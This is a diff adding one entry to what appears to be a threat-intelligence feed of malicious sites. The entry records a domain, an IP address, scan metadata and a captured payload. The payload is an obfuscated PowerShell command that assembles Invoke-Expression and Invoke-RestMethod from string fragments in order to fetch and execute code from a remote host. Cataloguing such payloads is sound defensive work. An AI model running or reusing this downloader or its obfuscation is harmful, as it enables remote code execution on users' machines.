@@ -1296,5 +1296,18 @@
     "ResolvedDownloadUrl": [],
     "ReportId": "cmxruh8sv05790omlq5y6p7uf",
     "ScannedAt": "2026-12-17T17:40:06.823000+00:00"
+  },
+  {
+    "UrlDomain": "kebabbey.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [],
+    "IP": [
+      "162.55.232.49"
+    ],
+    "Related": [],
+    "Payload": "powershell \"$cvH={$lyb='Invoke-~Expression'-split'\\~'; if($true){&($lyb[0]+$lyb[1])  $(while($true){&('Invoke-'+'RestMethod') ([regex]::Match('9qjateieriot[.]com/h9ux','9qj(.*)9ux').Groups[1].Value);break})}else{}};. $cvH\"",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxs01clt05a40omlzqc1dyhw",
+    "ScannedAt": "2026-12-17T20:15:42.938000+00:00"
   }
 ]
